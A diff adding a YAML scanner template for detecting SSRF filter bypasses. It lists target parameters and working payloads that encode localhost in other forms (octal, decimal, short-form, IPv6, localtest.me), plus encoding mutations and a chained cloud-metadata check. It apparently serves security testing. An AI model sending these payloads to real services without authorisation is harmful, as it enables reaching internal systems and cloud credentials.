@@ -1,0 +1,45 @@
+id: ssrf-localhost-filter-bypass
+vuln_class: ssrf
+title: SSRF localhost/allowlist filter bypass via alternate IP/host encodings
+tech_signature:
+  surface:
+  - url
+  - uri
+  - host
+  - proxy
+  - fetch
+  - redirect
+  - dest
+  - callback
+  backend:
+  - server-fetch
+  - proxy
+  - cloud
+injection_points:
+- in: json-body
+  field: url|uri|host|target
+- in: query-param
+  field: url|uri|dest|host
+payloads:
+- http://127.1/
+- http://0177.0.0.1/
+- http://2130706433/
+- http://[::1]/
+- http://localtest.me/
+mutations:
+- url-encode
+- double-encode
+oracle:
+  type: status-delta
+  signal: an alternate-encoding host reaches the internal service (distinct status/body/latency
+    vs a plainly-blocked 127.0.0.1 control), showing the allowlist/denylist was bypassed
+  detect:
+    status_differs_from_blocked_control: true
+severity: high
+impact_class: true
+waf_bypass: true
+chaining:
+- ssrf-cloud-metadata-oob
+sources:
+- corpus: payloadsallthethings
+  ref: Server Side Request Forgery/README.md
